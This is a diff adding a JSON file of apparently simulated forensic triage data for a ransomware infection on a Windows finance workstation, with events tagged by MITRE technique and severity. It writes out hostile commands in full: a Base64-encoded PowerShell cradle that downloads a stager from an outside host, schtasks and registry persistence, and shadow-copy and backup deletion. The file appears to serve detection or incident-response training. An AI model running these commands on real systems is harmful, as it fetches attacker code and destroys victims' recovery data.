@@ -1,0 +1,129 @@
+{
+  "host": "WS-FINANCE-04",
+  "os_version": "Windows 11 Enterprise 23H2 (Build 22631)",
+  "event_logs": [
+    {
+      "event_id": 4624,
+      "channel": "Security",
+      "timestamp": "2026-08-04T14:15:00Z",
+      "user": "FINANCE\\j.miller",
+      "title": "Interactive Workstation Logon",
+      "summary": "User FINANCE\\j.miller logged on interactively (LogonType=2) to WS-FINANCE-04",
+      "is_suspicious": false,
+      "severity": "INFO"
+    },
+    {
+      "event_id": 4688,
+      "channel": "Security",
+      "timestamp": "2026-08-04T14:22:15Z",
+      "user": "FINANCE\\j.miller",
+      "process_name": "WINWORD.EXE",
+      "command_line": "\"C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE\" \"C:\\Users\\j.miller\\Downloads\\invoice_urgent_Q3.docm\"",
+      "title": "User Opened Suspicious Macro Document",
+      "summary": "User opened suspicious document invoice_urgent_Q3.docm in Microsoft Word (WINWORD.EXE)",
+      "mitre_tactic": "Initial Access",
+      "mitre_technique": "T1566.001",
+      "is_suspicious": true,
+      "severity": "HIGH"
+    },
+    {
+      "event_id": 4104,
+      "channel": "Microsoft-Windows-PowerShell/Operational",
+      "timestamp": "2026-08-04T14:22:20Z",
+      "user": "FINANCE\\j.miller",
+      "process_name": "powershell.exe",
+      "command_line": "powershell.exe -NoP -NonI -W Hidden -Enc SQBFAFgAKABOAGUAdwAtAE8AYgBqAGUAYwB0ACAATgBlAHQALgBXAGUAYgBDAGwAaQBlAG4AdAApAC4ARABvAHcAbgBsAG8AYQBkAFMAdAByAGkAbgBnACgAJwBoAHQAdABwAHMAOgAvAC8AYwBkAG4ALQB1AHAAZABhAHQAZQAtAHQAZQBsAGUAbQBlAHQAcgB5AC4AYwBvAG0ALwBzAHQAYQBnAGUAcgAuAHAAcwAxACcAKQA=",
+      "title": "PowerShell Encoded Stager Execution Detected",
+      "summary": "PowerShell execution detected (spawned by WINWORD.EXE) running Base64 encoded WebClient DownloadString cradle to cdn-update-telemetry.com",
+      "mitre_tactic": "Execution",
+      "mitre_technique": "T1059.001",
+      "is_suspicious": true,
+      "severity": "CRITICAL"
+    },
+    {
+      "event_id": 4698,
+      "channel": "Security",
+      "timestamp": "2026-08-04T14:22:45Z",
+      "user": "FINANCE\\j.miller",
+      "command_line": "schtasks.exe /Create /SC ONLOGON /TN \"TelemetrySyncTask\" /TR \"C:\\ProgramData\\Nightfall\\nightfall_crypt.exe --persist\" /RU SYSTEM",
+      "title": "Malicious Scheduled Task Created for Persistence",
+      "summary": "Scheduled task 'TelemetrySyncTask' registered to execute C:\\ProgramData\\Nightfall\\nightfall_crypt.exe as SYSTEM",
+      "mitre_tactic": "Persistence",
+      "mitre_technique": "T1053.005",
+      "is_suspicious": true,
+      "severity": "HIGH"
+    },
+    {
+      "event_id": 4688,
+      "channel": "Security",
+      "timestamp": "2026-08-04T14:22:58Z",
+      "user": "NT AUTHORITY\\SYSTEM",
+      "process_name": "vssadmin.exe",
+      "command_line": "vssadmin.exe delete shadows /all /quiet && wbadmin DELETE SYSTEMSTATEBACKUP -keepVersions:0",
+      "title": "Volume Shadow Copy Deletion Prior to Encryption",
+      "summary": "vssadmin.exe delete shadows /all /quiet executed to inhibit system recovery before ransomware mass file encryption",
+      "mitre_tactic": "Impact",
+      "mitre_technique": "T1490",
+      "is_suspicious": true,
+      "severity": "CRITICAL"
+    }
+  ],
+  "registry": [
+    {
+      "category": "Windows Registry (Run Persistence)",
+      "key_path": "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run",
+      "value_name": "NightfallUpdater",
+      "value_data": "C:\\Users\\j.miller\\AppData\\Roaming\\Nightfall\\nightfall_crypt.exe --background",
+      "last_write_time": "2026-08-04T14:22:42Z",
+      "mitre_tactic": "Persistence",
+      "mitre_technique": "T1547.001",
+      "is_suspicious": true,
+      "severity": "CRITICAL"
+    },
+    {
+      "category": "Windows Registry (Services)",
+      "key_path": "HKLM\\SYSTEM\\CurrentControlSet\\Services\\WinDefendTelemetrySvc",
+      "value_name": "ImagePath",
+      "value_data": "rundll32.exe C:\\ProgramData\\Nightfall\\stage2_beacon.dll,ReflectiveLoader",
+      "last_write_time": "2026-08-04T14:22:48Z",
+      "mitre_tactic": "Persistence",
+      "mitre_technique": "T1543.003",
+      "is_suspicious": true,
+      "severity": "CRITICAL"
+    }
+  ],
+  "usb_history": [
+    {
+      "device_name": "SanDisk Cruzer Blade 64GB",
+      "vendor_id": "0781",
+      "product_id": "5567",
+      "serial_number": "4C530001190822114320",
+      "first_connected": "2026-08-04T11:05:12Z",
+      "last_connected": "2026-08-04T14:18:00Z",
+      "mount_point": "E:\\",
+      "is_suspicious": false,
+      "severity": "INFO"
+    }
+  ],
+  "startup_programs": [
+    {
+      "program_name": "NightfallSync.lnk",
+      "location": "C:\\Users\\j.miller\\AppData\\Roaming\\Microsoft\\Windows\\Start Menu\\Programs\\Startup",
+      "command": "powershell.exe -WindowStyle Hidden -File C:\\ProgramData\\Nightfall\\watchdog.ps1",
+      "timestamp": "2026-08-04T14:22:44Z",
+      "is_suspicious": true,
+      "severity": "HIGH"
+    }
+  ],
+  "scheduled_tasks": [
+    {
+      "task_name": "\\Microsoft\\Windows\\TelemetrySyncTask",
+      "action_command": "C:\\ProgramData\\Nightfall\\nightfall_crypt.exe --persist",
+      "run_as_user": "NT AUTHORITY\\SYSTEM",
+      "trigger": "At system startup and every 15 minutes",
+      "created_at": "2026-08-04T14:22:45Z",
+      "is_suspicious": true,
+      "severity": "HIGH"
+    }
+  ]
+}
